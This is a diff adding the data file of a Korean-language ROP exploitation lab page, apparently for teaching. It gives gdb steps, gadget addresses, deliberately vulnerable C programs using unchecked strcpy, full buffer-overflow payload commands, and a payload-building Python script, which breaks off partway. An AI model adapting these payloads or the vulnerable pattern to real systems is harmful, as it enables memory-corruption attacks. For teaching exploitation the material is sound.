+    out:"ret = 0x5655600a\npopret = 0x5655601e\npop2ret = 0x5655630a\npop3ret = 0x56556309\npop4ret = 0x56556308\naddesp_12 = 0x5655601b\naddesp_16 = 0x565560fe",
+    q:"⑧⑨ 를 적었나?", no:["<code>Not found</code> → 프로그램이 실행 전이다. 5-3 의 <code>b main</code>, <code>r</code> 을 먼저 한다."],
+    why:"가젯은 새로 넣는 코드가 아니라 <b>프로그램 안에 이미 있는</b> 명령 조각이고, 대개 <code>ret</code> 으로 끝난다. 스택에 코드를 넣어 실행하는 것이 아니라 이미 있는 코드의 주소만 적는 것이므로 DEP(NX)가 막지 못한다." },
+  { w:"dbg", t:"가젯이 정말 pop / ret 인지 보기",
+    say:"그 주소부터 명령 2개를 출력해서 확인한다.",
+    c:["x/2i 0x{{g1:x}}"],
+    see:"", out:"   0x5655601e <_init+30>:  pop    ebx\n   0x5655601f <_init+31>:  ret",
+    q:"pop ebx / ret 두 줄인가?", no:["다른 명령이 보인다 → ⑧ 을 잘못 적었다. 5-4 로 간다."],
+    why:"<code>pop</code> 한 번은 스택 맨 위 4바이트를 레지스터로 꺼내 버린다. 어느 레지스터인지는 상관없다. 버리는 것이 목적이다. <code>x/3i 0x{{g2:x}}</code> 를 치면 pop2ret 도 볼 수 있다: <code>pop edi</code> / <code>pop ebp</code> / <code>ret</code>." },
+  { w:"dbg", t:"함수 주소 읽기",
+    say:"rop1b 의 함수 주소를 읽는다. rop1a 의 ①②③ 과는 다른 값이다.",
+    d:"아래 네 명령을 치고 기록표 ⑤⑥⑦ 에 적는다. <code>exit</code> 는 ④ 와 같은 값인지만 확인한다.",
+    c:["p rop1","p rop2","p rop3","p exit"],
+    see:"검증 환경에서 나온 값:",
+    out:"$1 = {<text variable, no debug info>} 0x565561b9 <rop1>\n$2 = {<text variable, no debug info>} 0x565561e4 <rop2>\n$3 = {<text variable, no debug info>} 0x56556212 <rop3>\n$4 = {<text variable, no debug info>} 0xf7e11950 <exit>",
+    q:"⑤⑥⑦ 을 적었고 exit 가 ④ 와 같나?", no:["exit 가 ④ 와 다르다 → 그 사이에 ASLR 이 켜졌거나(0-3) 한쪽을 실행 전에 읽었다."],
+    why:"<code>exit</code> 는 같은 libc 안에 있어서 프로그램이 바뀌어도 그대로다." },
+  { w:"dbg", t:"gdb 나가기",
+    say:"필요한 값을 다 읽었다.",
+    c:["q"],
+    see:"<code>Quit anyway? (y or n)</code> 에 <code>y</code> <kbd>Enter</kbd>." },
+]},
+
+{ id:"s6", no:"6", name:"[2차] 익스플로잇", mn:"[2차] 익스플로잇",
+  goal:"함수 주소 사이에 가젯 주소와 인자를 끼워 넣은 페이로드를 rop1b 에 넣는다.", steps:[
+  { w:"cmd", t:"페이로드를 넣어 실행",
+    say:"도면 B-4 의 상자를 왼쪽부터 이어 붙인 것이다. <code>rop2</code> 뒤에 가젯 주소와 인자 1개, <code>rop3</code> 뒤에 가젯 주소와 인자 2개가 따라붙는다.",
+    c:["./rop1b "+ONE2], src:["one2"],
+    see:"세 줄이 인자 값과 함께 찍히고, 오류 메시지 없이 프롬프트가 돌아온다.", out:"ROP 1!\nROP 2: beefbeef!\nROP 3: deaddead, c0d3c0d3!",
+    q:"세 줄이 값과 함께 찍히고 조용히 끝났나?", no:[
+      "<code>ROP 3: …</code> 뒤에 <code>Segmentation fault</code> → 마지막 주소(④ exit)가 틀렸다.",
+      "<code>ROP 2: beefbeef!</code> 뒤에 죽는다 → ⑧ popret 또는 ⑦ 이 틀렸다.",
+      "<code>ROP 1!</code> 뒤에 죽는다 → ⑥ 이 틀렸다. 아무것도 안 찍히면 ⑤ 또는 ASLR(0-3)."],
+    why:String.raw`<code>\xef\xbe\xef\xbe</code> 는 <code>0xbeefbeef</code>, <code>\xad\xde\xad\xde</code> 는 <code>0xdeaddead</code>, <code>\xd3\xc0\xd3\xc0</code> 은 <code>0xc0d3c0d3</code> 이다. 주소가 아니라 인자 값이지만 스택에 4바이트로 놓이는 것은 같아서 똑같이 뒤집어 적는다. 찍힌 값이 넣은 값과 같다는 것은 함수가 스택의 그 자리를 인자로 읽었다는 뜻이다.` },
+]},
+
+{ id:"s7", no:"7", name:"[2차] 가젯 동작 확인", mn:"[2차] 가젯 확인",
+  goal:"rop3() 이 돌아가는 순간부터 한 줄씩 실행해, 가젯이 인자 2개를 치우고 exit 로 넘어가는 것을 본다.", steps:[
+  { w:"dbg", t:"rop3 의 ret 에 중단점을 걸고 실행",
+    say:["rop1b 를 gdb 로 연다.", "<code>rop3()</code> 의 <code>ret</code> 에 중단점을 건다. rop1b 의 rop3 은 인자를 다루느라 조금 길어져서 +48 이 <code>ret</code> 이다. <code>disas rop3</code> 으로 확인할 수 있다.", "6-1 과 같은 페이로드로 실행한다. 세 줄이 다 찍힌 뒤, <code>rop3()</code> 이 돌아가기 직전에 멈춘다."],
+    c:["sh:gdb rop1b","b *rop3+48","r "+ONE2],
+    see:"<code>ROP 1!</code> ~ <code>ROP 3: …</code> 이 찍히고, 마지막 줄 <code>Breakpoint 1, 0x56556242 in rop3 ()</code>. stack 칸:",
+    out:String.raw`=> 0x56556242 <rop3+48>:  ret
+   …
+0000| 0xffffdc70 ("\ncUV\255ޭ\336\323\300\323\300P\031\341", <incomplete sequence \367>)
+0004| 0xffffdc74 --> 0xdeaddead
+0008| 0xffffdc78 --> 0xc0d3c0d3
+0012| 0xffffdc7c --> 0xf7e11950 (<exit>:  call   0xf7f1c369)`,
+    q:"0004 / 0008 / 0012 줄이 deaddead, c0d3c0d3, exit 인가?", no:["<code>Breakpoint 1</code> 전에 <code>SIGSEGV</code> 로 멈췄다 → 6-1 이 성공한 뒤에 한다."],
+    why:String.raw`맨 윗줄이 주소가 아니라 문자열처럼 보이는 것은 pop2ret 주소 <code>0x5655630a</code> 의 바이트 <code>0a 63 55 56</code> 이 글자(<code>\n</code>, <code>c</code>, <code>U</code>, <code>V</code>)로 읽히기 때문이다. 값은 맞게 들어가 있다. 그 아래가 <code>rop3</code> 의 인자 두 개, 그 아래가 <code>exit</code> 다.` },
+  { w:"dbg", t:"ret → 가젯에 도착",
+    say:"명령 한 줄만 실행한다. <code>ret</code> 이 맨 위의 pop2ret 주소를 꺼내 그리로 점프한다.",
+    c:["si"],
+    see:"EIP 가 ⑨ 의 주소가 되고, code 칸에 가젯의 세 명령이 보인다. 스택 맨 위는 <code>0xdeaddead</code>.",
+    out:"EIP: 0x5655630a (<__libc_csu_init+90>:  pop    edi)\n   …\n=> 0x5655630a <__libc_csu_init+90>:  pop    edi\n   0x5655630b <__libc_csu_init+91>:  pop    ebp\n   0x5655630c <__libc_csu_init+92>:  ret\n   …\n0000| 0xffffdc74 --> 0xdeaddead\n0004| 0xffffdc78 --> 0xc0d3c0d3\n0008| 0xffffdc7c --> 0xf7e11950 (<exit>:  call   0xf7f1c369)",
+    why:"가젯은 rop1b 안의 <code>__libc_csu_init</code> 이라는 함수의 끝부분이다. 컴파일러가 프로그램마다 붙여 주는 시작 코드라서, 내가 짠 코드가 아닌데도 들어 있다. 이름에 libc 가 들어가지만 libc 라이브러리가 아니라 프로그램 자체 안에 있는 코드다." },
+  { w:"dbg", t:"pop edi",
+    say:"첫 번째 <code>pop</code> 이 스택 맨 위의 <code>0xdeaddead</code> 를 EDI 로 꺼내 버린다.",
+    c:["si"],
+    see:"EDI 가 <code>0xdeaddead</code> 가 되고, 스택 맨 위는 <code>0xc0d3c0d3</code>.",
+    out:"EDI: 0xdeaddead\nESP: 0xffffdc78 --> 0xc0d3c0d3\n   …\n=> 0x5655630b <__libc_csu_init+91>:  pop    ebp" },
+  { w:"dbg", t:"pop ebp",
+    say:"두 번째 <code>pop</code> 이 <code>0xc0d3c0d3</code> 을 EBP 로 꺼내 버린다.",
+    c:["si"],
+    see:"EBP 가 <code>0xc0d3c0d3</code> 이 되고, 스택 맨 위에 <code>exit</code> 주소만 남는다. 다음 명령은 <code>ret</code>.",
+    out:"EBP: 0xc0d3c0d3\nESP: 0xffffdc7c --> 0xf7e11950 (<exit>:  call   0xf7f1c369)\n   …\n=> 0x5655630c <__libc_csu_init+92>:  ret",
+    q:"스택 맨 위가 exit 인가?", no:["<code>si</code> 를 더 많이 쳤다면 <code>q</code> → 7-1 부터 다시 한다."],
+    why:"인자 2개가 치워졌다. 가젯이 없었다면 <code>rop3()</code> 의 <code>ret</code> 은 <code>0xdeaddead</code> 를 주소로 믿고 점프해서 죽었을 것이다." },
+  { w:"dbg", t:"ret → exit 에 도착",
+    say:"가젯의 <code>ret</code> 이 <code>exit</code> 주소를 꺼내 점프한다.",
+    c:["si"],
+    see:"EIP 가 ④ 의 주소이고 마지막 줄이 아래와 같다.",
+    out:"EIP: 0xf7e11950 (<exit>:  call   0xf7f1c369)\n   …\n0xf7e11950 in exit () from /lib32/libc.so.6" },
+  { w:"dbg", t:"끝까지 실행하고 나가기",
+    say:["<code>exit()</code> 가 프로그램을 끝낸다.", "프로그램이 끝났으므로 바로 나간다."],
+    c:["c","q"],
+    see:"<code>c</code> 뒤에 아래 줄이 나온다(process 번호는 다르다).", out:"[Inferior 1 (process 126) exited normally]",
+    why:"<code>popret</code> 가젯도 같은 방식으로 동작한다. <code>pop</code> 이 한 번뿐이라 값 하나만 치우고 <code>ret</code> 한다는 점만 다르다." },
+]},
+
+{ id:"s8", no:"8", name:"Python 으로 페이로드 만들기", mn:"Python 스크립트",
+  goal:"주소를 손으로 뒤집지 않고 Python 으로 만든다. 2차 체인을 스크립트로 다시 실행한다.", steps:[
+  { w:"py", t:"리틀엔디언 변환기",
+    say:["Python 2 대화형 창을 연다. <code>&gt;&gt;&gt;</code> 프롬프트가 나온다.", null, String.raw`주소 <code>0x565561d4</code> 를 4바이트로 묶고(<code>struct.pack</code>), 바이트마다 16진수 두 글자로 바꿔 사이에 <code>\x</code> 를 끼운다.`, "대화형 창을 닫는다."],
+    c:["sh:python","import struct",String.raw`'\\x' + '\\x'.join(x.encode('hex') for x in struct.pack('I', 0x565561d4)).encode("utf-8")`,"exit()"],
+    src:["lec"],
+    see:String.raw`셋째 명령 바로 아래에 결과가 나온다. 역슬래시가 두 개씩 보이는 것은 Python 이 문자열을 따옴표로 감싸 보여 줄 때의 표기이고, 실제 글자는 <code>\xd4\x61\x55\x56</code> 이다.`,
+    out:String.raw`'\\xd4\\x61\\x55\\x56'`,
+    q:"d4 61 55 56 순서로 나왔나?", no:["<code>SyntaxError</code> → 따옴표가 섞였다. 복사 버튼으로 다시 한다."],
+    why:"<code>0x565561d4</code> 는 rop1a 의 <code>rop2</code> 주소(기록표 ②)다. 숫자를 다른 주소로 바꾸면 3-1, 6-1 에 넣은 문자열을 직접 만들 수 있다. 기록표 칸 아래의 작은 글씨가 같은 계산의 결과다." },
+  { w:"ed", t:"payload.py 의 주소 확인하고 고치기",
+    say:String.raw`<code>payload.py</code> 는 6-1 의 한 줄 명령을 스크립트로 옮긴 것이다. 주소를 숫자로 적어 두면 <code>struct.pack("I", 주소)</code> 가 리틀엔디언 4바이트로 바꿔 주므로 직접 뒤집을 필요가 없다. 파일에는 검증 환경의 주소가 적혀 있다.`,
+    d:"아래 명령으로 파일을 열고, 표에서 <b>고친다</b> 로 표시된 줄이 있으면 값을 바꾼다. 저장은 <kbd>Ctrl</kbd>+<kbd>O</kbd> → <kbd>Enter</kbd>, 나가기는 <kbd>Ctrl</kbd>+<kbd>X</kbd>. 전부 <b>그대로 둔다</b> 면 값만 확인하고 <kbd>Ctrl</kbd>+<kbd>X</kbd> 로 나온다.<div id=\"paytable\"></div>",
+    c:["nano payload.py"], src:["payload"],
+    see:"나오면 프롬프트가 돌아온다. <code>grep \"= 0x\" payload.py</code> 를 치면 주소 여섯 줄을 다시 볼 수 있다.",
+    q:"표의 “고친다” 줄을 파일에서 모두 바꿨나? (없으면 그대로 진행)", no:["Windows 에서 <code>main\\payload.py</code> 를 메모장으로 열어 고쳐도 된다. 같은 파일이다."],
+    why:"rop1 · rop2 · rop3 과 가젯 주소는 같은 이미지에서 컴파일하면 늘 같다. PC 에 따라 달라질 수 있는 것은 <code>exit_addr</code> 뿐이다." },
+  { w:"cmd", t:"스크립트 실행",
+    say:"스크립트가 페이로드를 조립해 <code>./rop1b '페이로드'</code> 를 실행한다.",
+    c:["python payload.py"],
+    see:"", out:"ROP 1!\nROP 2: beefbeef!\nROP 3: deaddead, c0dec0de!",
+    q:"세 줄이 찍히고 조용히 끝났나?", no:[
+      "세 줄 뒤에 <code>Segmentation fault</code> → <code>exit_addr</code> 줄이 내 값과 다르다. 8-2 로 간다.",
+      "<code>sh: 1: ./rop1b: not found</code> → 공정 5-2 의 컴파일을 하지 않았다."],
+    why:"<code>rop3</code> 의 둘째 인자를 6-1 의 <code>c0d3c0d3</code> 이 아니라 <code>c0dec0de</code> 로 적어 두었다. 다른 값을 넣었더니 다른 값이 찍혔으므로, 찍히는 값이 정말 내가 스택에 넣은 값이라는 것을 다시 확인할 수 있다." },
+]},
+
+{ id:"s9", no:"9", name:"정리", mn:"정리",
+  goal:"실습용으로 끈 ASLR 을 다시 켜고 실습 창을 닫는다.", steps:[
+  { w:"cmd", t:"ASLR 다시 켜기",
+    say:["0-3 에서 끈 설정을 원래 값 2로 되돌린다.", "바뀌었는지 본다."],
+    c:["echo 2 > /proc/sys/kernel/randomize_va_space","cat /proc/sys/kernel/randomize_va_space"],
+    see:"", out:"2",
+    q:"2 가 찍혔나?", no:["이 단계를 건너뛰어도 lab_start.bat 이 창을 닫을 때 2로 되돌린다. PC 를 다시 켜도 2로 돌아온다."],
+    why:"ASLR 이 켜진 상태에서 3-1 의 명령을 다시 쳐 보면 아무것도 찍히지 않고 <code>Segmentation fault</code> 가 난다. 같은 페이로드가 주소 하나 때문에 통하지 않게 된다는 것을 직접 볼 수 있다." },
+  { w:"cmd", t:"실습 창 닫기",
+    say:"컨테이너에서 나간다.",
+    c:["exit"],
+    see:"창에 <code>Lab closed. ASLR restored to 2.</code> 가 나온다. 아무 키나 누르면 닫힌다. 만든 파일(rop1a, rop1b, 고친 payload.py)은 <code>main</code> 폴더에 남는다.",
+    why:"다시 실습하려면 lab_start.bat 을 더블클릭해 0-3 부터 한다. 완전히 처음부터 하려면 <code>main</code> 폴더의 <code>rop1a</code>, <code>rop1b</code> 를 지우고 이 페이지 맨 위의 <b>체크·기록 초기화</b> 를 누른다." },
+]},
+];
+
+// ---------- 소스 발췌 (실습 폴더의 파일에서 그대로 가져온 것) ----------
+// cut:true 는 일부를 생략했다는 뜻이다. kind 가 있으면 "소스 보기" 대신 그 이름으로 표시한다.
+const SRC = {
+bat: { file:"lab_start.bat", fn:"실습 창 열기", label:"실습 창을 여는 배치 파일", cut:true,
+  code:String.raw`docker image inspect rop-lab >nul 2>&1
+if errorlevel 1 (
+  docker build -t rop-lab env
+)
+
+docker run --rm -it --privileged --hostname rop-lab --name rop-lab -v "%~dp0main:/root/labs/rop1" rop-lab
+
+rem Safety net: put ASLR back to its default in case the cleanup step was skipped.
+docker run --rm --privileged rop-lab sh -c "echo 2 > /proc/sys/kernel/randomize_va_space" >nul 2>&1`,
+  parts:[
+   [String.raw`docker build -t rop-lab env`, "env 폴더의 Dockerfile 로 실습 이미지를 만든다. 이미지가 이미 있으면 건너뛴다"],
+   [String.raw`docker run --rm -it … rop-lab`, "이미지로 컨테이너를 띄우고 그 안의 셸을 연다. <code>--rm</code> 이라 창을 닫으면 컨테이너는 지워진다"],
+   [String.raw`--privileged`, "컨테이너 안에서 커널 설정(ASLR)을 바꾸고, gdb 가 프로그램을 붙잡을 수 있게 한다"],
+   [String.raw`-v "%~dp0main:/root/labs/rop1"`, "이 배치 파일 옆의 main 폴더를 컨테이너의 /root/labs/rop1 로 연결한다. 양쪽에서 같은 파일이 보인다"],
+   [String.raw`echo 2 > …/randomize_va_space`, "창이 닫힐 때 ASLR 을 기본값 2로 되돌린다. 공정 9를 건너뛴 경우를 위한 것이다"],
+  ],
+  pts:[
+   "컨테이너는 실습 창을 닫으면 사라지지만, <code>main</code> 폴더는 Windows 쪽에 있어서 만든 파일이 남는다.",
+   "이미지 이름은 <code>rop-lab</code>, 크기는 약 790MB 다. 지우려면 Windows 터미널에서 <code>docker rmi rop-lab</code>."] },
+
+docker: { file:"env\\Dockerfile", fn:"실습 환경", label:"실습 환경 정의", cut:true,
+  code:String.raw`FROM debian:11.0
+
+RUN printf '%s\n' \
+      'deb [check-valid-until=no] http://snapshot.debian.org/archive/debian/20210820T000000Z bullseye main' \
+      'deb [check-valid-until=no] http://snapshot.debian.org/archive/debian-security/20210820T000000Z bullseye-security main' \
+      > /etc/apt/sources.list \
+ && apt-get update \
+ && apt-get install -y --no-install-recommends \
+      gcc gcc-multilib gdb python2 python-is-python2 nano vim-tiny file less
+
+ADD https://github.com/longld/peda/archive/refs/heads/master.tar.gz /tmp/peda.tar.gz
+RUN mkdir /root/peda \
+ && tar xzf /tmp/peda.tar.gz -C /root/peda --strip-components=1 \
+ && printf '%s\n' \
+      'source ~/peda/peda.py' \
+      'python config.Option.set("clearscr", "off"); config.Option.set("autosave", "off")' \
+      > /root/.gdbinit
+
+WORKDIR /root/labs/rop1`,
+  parts:[
+   [String.raw`FROM debian:11.0`, "2021년 8월에 나온 Debian 11.0. Python 2 와 gdb-peda 가 문제없이 도는 세대다"],
+   [String.raw`snapshot.debian.org/…/20210820T000000Z`, "패키지를 2021-08-20 시점의 것으로 고정한다. 언제 어디서 만들어도 같은 버전이 깔린다"],
+   [String.raw`gcc gcc-multilib`, "gcc 10.2.1 과, 32비트(<code>-m32</code>) 컴파일에 필요한 라이브러리"],
+   [String.raw`gdb  +  peda`, "gdb 10.1 과, 화면을 보기 좋게 꾸며 주고 pattern · ropgadget 명령을 더해 주는 gdb-peda"],
+   [String.raw`python2 python-is-python2`, "Python 2.7.18. <code>python</code> 이라고 치면 Python 2 가 실행된다"],
+   [String.raw`clearscr off`, "멈출 때마다 화면을 지우지 않게 한다. 프로그램이 찍은 <code>ROP 1!</code> 같은 출력이 위에 남는다"],
+   [String.raw`autosave off`, "작업 폴더에 peda-session-*.txt 파일을 남기지 않게 한다"],
+  ],
+  pts:[
+   "날짜를 고정한 이유: Debian 11 의 최신 glibc(2.31-13+deb11u14)로 만들면 <code>exit</code> 주소가 <code>0xf7e0ea00</code> 처럼 <code>00</code> 으로 끝난다. 00 바이트는 인자로 넘길 수 없어서 이 실습의 페이로드가 성립하지 않는다. 11.0 시점의 glibc 2.31-13 에서는 exit 가 <code>…950</code> 으로 끝나서 문제가 없다. 둘 다 직접 만들어서 확인했다.",
+   "같은 이미지에서 rop1a, rop1b 를 컴파일하면 함수와 가젯의 주소가 어느 PC 에서나 이 설명서의 예시와 같다."] },
+
+rop1a: { file:"rop1a.c", fn:"vulnerable() · main()", label:"1차 체인의 취약 프로그램",
+  code:String.raw`/*
+ * rop1a.c - ROP chaining lab, part 1: call three functions that take no arguments
+ *
+ * vulnerable() copies its argument into a 100-byte stack buffer without checking the length.
+ * rop1(), rop2() and rop3() are never called when the program runs normally.
+ *
+ * Build: gcc -m32 -fno-stack-protector -z execstack rop1a.c -o rop1a
+ */
+#include <stdio.h>
+#include <string.h>
+
+void rop1()
+{
+    printf("ROP 1!\n");
+}
+
+void rop2()
+{
+    printf("ROP 2!\n");
+}
+
+void rop3()
+{
+    printf("ROP 3!\n");
+}
+
+void vulnerable(char* string)
+{
+    char buffer[100];
+    strcpy(buffer, string);
+}
+
+int main(int argc, char** argv)
+{
+    vulnerable(argv[1]);
+    return 0;
+}`,
+  parts:[
+   [String.raw`rop1()  rop2()  rop3()`, "한 줄을 찍고 끝나는 함수. main 도 vulnerable 도 이 함수들을 부르지 않는다"],
+   [String.raw`char buffer[100];`, "vulnerable() 의 스택에 잡히는 100바이트 칸. 넘치게 할 대상"],
+   [String.raw`strcpy(buffer, string);`, "string 을 00 바이트가 나올 때까지 buffer 에 복사한다. 길이를 검사하지 않는 <b>버그</b>"],
+   [String.raw`vulnerable(argv[1]);`, "프로그램의 첫 번째 인자를 그대로 넘긴다. 인자가 곧 공격 입력이다"],
+   [String.raw`return 0;`, "vulnerable() 이 정상적으로 돌아올 곳. 여기로 돌아오는 주소를 덮는다"],
+  ],
+  pts:[
+   "<code>buffer</code> 보다 높은 주소에 저장된 EBP 와 복귀 주소가 있다(도면 B-1). 100바이트를 넘겨 쓰면 차례로 덮인다.",
+   "<code>strcpy</code> 는 00 에서 멈추므로 페이로드 중간에 00 바이트가 있으면 그 뒤는 복사되지 않는다.",
+   "인자 없이 <code>./rop1a</code> 만 실행하면 <code>argv[1]</code> 이 비어 있어서 <code>Segmentation fault</code> 가 난다. 공격과는 상관없는 현상이다."] },
+
+gcc: { kind:"명령 풀이", file:"gcc", fn:"컴파일 옵션", label:"컴파일 명령",
+  code:String.raw`gcc -m32 -fno-stack-protector -z execstack rop1a.c -o rop1a`,
+  parts:[
+   [String.raw`gcc rop1a.c -o rop1a`, "rop1a.c 를 컴파일해 실행 파일 rop1a 를 만든다"],
+   [String.raw`-m32`, "32비트(x86) 실행 파일로 만든다. 주소가 4바이트이고, 함수 인자를 스택으로 넘긴다"],
+   [String.raw`-fno-stack-protector`, "스택 카나리를 넣지 않는다. 카나리가 있으면 복귀 주소를 덮는 순간 들켜서 프로그램이 중단된다"],
+   [String.raw`-z execstack`, "스택을 실행 가능으로 표시한다(DEP 를 끈다)"],
+  ],
+  pts:[
+   "<code>-z execstack</code> 을 빼고(DEP 를 켠 채) 컴파일해도 3-1 의 페이로드는 똑같이 동작한다. 직접 해 보면 확인할 수 있다. ROP 는 스택에 넣은 코드를 실행하는 것이 아니라, 이미 있는 코드의 주소만 스택에 늘어놓기 때문이다. ROP 가 DEP 를 우회하는 기법이라는 말이 이 뜻이다.",
+   "주소를 고정하는 옵션(<code>-no-pie</code>)이 없어서 함수 주소가 <code>0x5655…</code> 로 나온다."] },
+
+one1: { kind:"명령 풀이", file:"셸", fn:"1차 익스플로잇", label:"익스플로잇 명령 (주소는 예시 값)",
+  code:String.raw`./rop1a "$(python -c 'print "A"*108 + "BBBB" + "\xa9\x61\x55\x56" + "\xd4\x61\x55\x56" + "\xff\x61\x55\x56" +  "\x50\x19\xe1\xf7"')"`,
+  parts:[
+   [String.raw`./rop1a "…"`, "rop1a 를 인자 한 개로 실행한다. 큰따옴표가 있어야 어떤 바이트가 섞여도 한 덩어리로 넘어간다"],
+   [String.raw`$( … )`, "괄호 안 명령의 출력으로 그 자리를 바꾼다. 출력 맨 끝의 줄바꿈은 떼어낸다"],
+   [String.raw`python -c '…'`, "작은따옴표 안의 Python 2 코드를 실행한다"],
+   [String.raw`print …`, "문자열을 바이트 그대로 출력한다. Python 2 의 문법이다"],
+   [String.raw`"A"*108`, "버퍼와 그 위 8바이트를 채우는 A 108개"],
+   [String.raw`"BBBB"`, "저장된 EBP 자리의 4바이트"],
+   [String.raw`"\xa9\x61\x55\x56"`, "0x565561a9 = rop1. vulnerable() 의 복귀 주소 자리에 들어간다"],
+   [String.raw`"\xd4\x61\x55\x56"`, "0x565561d4 = rop2. rop1() 이 돌아갈 주소가 된다"],
+   [String.raw`"\xff\x61\x55\x56"`, "0x565561ff = rop3. rop2() 가 돌아갈 주소가 된다"],
+   [String.raw`"\x50\x19\xe1\xf7"`, "0xf7e11950 = exit. PC 에 따라 달라질 수 있는 유일한 값"],
+  ],
+  pts:[
+   "식으로 쓰면 <code>payload = AAAA… + BBBB + &amp;rop1 + &amp;rop2 + &amp;rop3 + &amp;exit</code> 다. 도면 B-3 의 상자 순서와 같다.",
+   "리틀엔디언: x86 은 4바이트 숫자를 낮은 바이트부터 메모리에 놓는다. 그래서 <code>0x565561a9</code> 를 <code>a9 61 55 56</code> 순서로 적는다.",
+   "주소에 00 바이트가 있으면 안 된다. 인자는 00 에서 끝나는 문자열이고, <code>strcpy</code> 도 00 에서 복사를 멈춘다.",
+   "Python 3 에서는 이 명령이 동작하지 않는다. <code>print</code> 뒤에 괄호가 없으면 문법 오류다."] },
+
+rop1b: { file:"rop1b.c", fn:"rop2(int a) · rop3(int a, int b)", label:"2차 체인의 취약 프로그램",
+  code:String.raw`/*
+ * rop1b.c - ROP chaining lab, part 2: call functions that take arguments
+ *
+ * Same bug as rop1a.c. This time rop2() takes one argument and rop3() takes two,
+ * so the payload must also put the arguments on the stack and clean them up
+ * with "pop; ret" gadgets.
+ *
+ * Build: gcc -m32 -fno-stack-protector -z execstack rop1b.c -o rop1b
+ */
+#include <stdio.h>
+#include <string.h>
+
+void rop1()
+{
+    printf("ROP 1!\n");
+}
+
+void rop2(int a)
+{
+    printf("ROP 2: %x!\n", a);
+}
+
+void rop3(int a, int b)
+{
+    printf("ROP 3: %x, %x!\n", a, b);
+}
+
+void vulnerable(char* string)
+{
+    char buffer[100];
+    strcpy(buffer, string);
+}
+
+int main(int argc, char** argv)
+{
+    vulnerable(argv[1]);
+    return 0;
+}`,
+  parts:[
+   [String.raw`void rop2(int a)`, "인자 1개를 받아 16진수로 찍는다"],
+   [String.raw`void rop3(int a, int b)`, "인자 2개를 받아 16진수로 찍는다"],
+   [String.raw`%x`, "값을 16진수로 출력한다. 0xbeefbeef 를 넘기면 beefbeef 가 찍힌다"],
+   [String.raw`vulnerable()  main()`, "rop1a 와 같다. 버그도 그대로다"],
+  ],
+  pts:[
+   "32비트 x86 에서 함수는 인자를 스택에서 읽는다. 함수에 들어선 순간 [esp] 가 돌아갈 주소, [esp+4] 가 첫 번째 인자, [esp+8] 이 두 번째 인자다.",
+   "그래서 페이로드에 <b>함수 주소 · 돌아갈 주소 · 인자</b> 순서로 적으면, 함수는 그 값을 인자로 읽는다.",
+   "문제는 함수가 끝나도 인자가 스택에 남는다는 것이다. 돌아갈 주소 자리에 <code>pop; ret</code> 가젯을 적어서 인자를 치우고 다음 함수로 넘어간다."] },
+
+one2: { kind:"명령 풀이", file:"셸", fn:"2차 익스플로잇", label:"익스플로잇 명령 (주소는 예시 값)",
+  code:String.raw`./rop1b "$(python -c 'print "A"*108 + "BBBB" + "\xb9\x61\x55\x56" + "\xe4\x61\x55\x56" + "\x1e\x60\x55\x56" + "\xef\xbe\xef\xbe" + "\x12\x62\x55\x56" + "\x0a\x63\x55\x56" + "\xad\xde\xad\xde" + "\xd3\xc0\xd3\xc0" + "\x50\x19\xe1\xf7" ')"`,
+  parts:[
+   [String.raw`"\xb9\x61\x55\x56"`, "0x565561b9 = rop1"],
+   [String.raw`"\xe4\x61\x55\x56"`, "0x565561e4 = rop2"],
+   [String.raw`"\x1e\x60\x55\x56"`, "0x5655601e = pop ret 가젯. rop2 가 돌아갈 주소 자리"],
+   [String.raw`"\xef\xbe\xef\xbe"`, "0xbeefbeef. rop2 의 인자"],
+   [String.raw`"\x12\x62\x55\x56"`, "0x56556212 = rop3"],
+   [String.raw`"\x0a\x63\x55\x56"`, "0x5655630a = pop pop ret 가젯. rop3 이 돌아갈 주소 자리"],
+   [String.raw`"\xad\xde\xad\xde"`, "0xdeaddead. rop3 의 첫 번째 인자"],
+   [String.raw`"\xd3\xc0\xd3\xc0"`, "0xc0d3c0d3. rop3 의 두 번째 인자"],
+   [String.raw`"\x50\x19\xe1\xf7"`, "0xf7e11950 = exit. PC 에 따라 달라질 수 있는 유일한 값"],
+  ],
+  pts:[
+   "도면 B-4 의 상자 순서 그대로다.",
+   String.raw`<code>\x0a</code> 는 줄바꿈 문자지만 큰따옴표 안에서는 그대로 전달된다. <code>$( )</code> 가 떼어내는 것은 출력 맨 끝의 줄바꿈뿐이다.`,
+   "인자 값은 눈에 잘 띄는 16진수 낱말(beefbeef, deaddead)을 쓴 것이다. 00 바이트만 없으면 아무 값이나 된다."] },
+
+lec: { kind:"명령 풀이", file:"python", fn:"리틀엔디언 변환", label:"변환 코드",
+  code:String.raw`import struct
+'\\x' + '\\x'.join(x.encode('hex') for x in struct.pack('I', 0x565561d4)).encode("utf-8")`,
+  parts:[
+   [String.raw`struct.pack('I', 0x565561d4)`, "숫자를 부호 없는 4바이트로 묶는다. x86 이라 낮은 바이트부터 d4 61 55 56 순서가 된다"],
+   [String.raw`x.encode('hex') for x in …`, "바이트 하나하나를 16진수 두 글자로 바꾼다: d4, 61, 55, 56. Python 2 에만 있는 기능이다"],
+   [String.raw`'\\x'.join(…)`, String.raw`사이사이에 \x 를 끼워 잇는다`],
+   [String.raw`'\\x' + …`, String.raw`맨 앞에도 \x 를 붙인다`],
+   [String.raw`.encode("utf-8")`, "결과를 바이트 문자열로 둔다. Python 2 에서는 값이 달라지지 않는다"],
+  ],
+  pts:[
+   String.raw`코드에서 <code>'\\x'</code> 라고 적은 것은 “역슬래시 한 글자 + x” 라는 뜻이다. 역슬래시를 글자로 쓰려면 두 번 적어야 한다.`,
+   "결과는 3-1, 6-1 의 명령에 그대로 넣을 수 있는 글자열이다."] },
+
+payload: { file:"payload.py", fn:"2차 체인 스크립트", label:"struct.pack 으로 페이로드를 만드는 스크립트",
+  code:String.raw`#!/usr/bin/env python
+# payload.py - build the 2nd ROP chain with struct.pack and run ./rop1b with it (Python 2)
+#
+# Replace the six addresses below with the values you read in gdb (steps 5-4 and 5-6).
+import os
+import struct
+
+pop_ret     = 0x5655601e   # ropgadget: popret
+pop_pop_ret = 0x5655630a   # ropgadget: pop2ret
+rop1        = 0x565561b9   # p rop1
+rop2        = 0x565561e4   # p rop2
+rop3        = 0x56556212   # p rop3
+exit_addr   = 0xf7e11950   # p exit  (can differ from PC to PC)
+
+# Overflow: 108 bytes up to the saved EBP, then the saved EBP itself
+payload  = "A" * 108
+payload += "BBBB"
+
+# rop1()
+payload += struct.pack("I", rop1)
+
+# rop2(0xbeefbeef): the function, where it returns to (pop; ret), its argument
+payload += struct.pack("I", rop2)
